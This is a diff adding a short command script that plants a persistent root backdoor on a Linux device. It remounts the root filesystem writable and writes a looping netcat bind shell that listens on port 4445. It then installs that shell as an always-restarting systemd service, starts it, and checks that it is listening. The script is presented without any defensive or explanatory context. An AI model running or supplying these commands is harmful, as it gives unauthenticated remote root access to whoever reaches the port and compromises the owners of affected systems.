@@ -1,0 +1,18 @@
+id
+uname -a
+cat /proc/cmdline
+mount -o remount,rw /
+df -h
+ls /etc/systemd/system
+printf '%s\n' '#!/bin/sh' 'while true; do' '  rm -f /tmp/p5' '  mkfifo /tmp/p5' '  cat /tmp/p5 | /bin/sh | /bin/busybox nc -l -p 4445 >/tmp/p5' '  sleep 1' 'done' > /etc/rootshell.sh
+chmod +x /etc/rootshell.sh
+cat /etc/rootshell.sh
+printf '%s\n' '[Unit]' 'Description=root shell on 4445' 'After=network.target' '' '[Service]' 'ExecStart=/bin/sh /etc/rootshell.sh' 'Restart=always' 'RestartSec=2' '' '[Install]' 'WantedBy=multi-user.target' > /etc/systemd/system/rootshell.service
+cat /etc/systemd/system/rootshell.service
+systemctl daemon-reload
+systemctl enable rootshell.service
+systemctl start rootshell.service
+sleep 2
+netstat -ltn
+ls -l /etc/rootshell.sh /etc/systemd/system/rootshell.service
+systemctl status rootshell.service
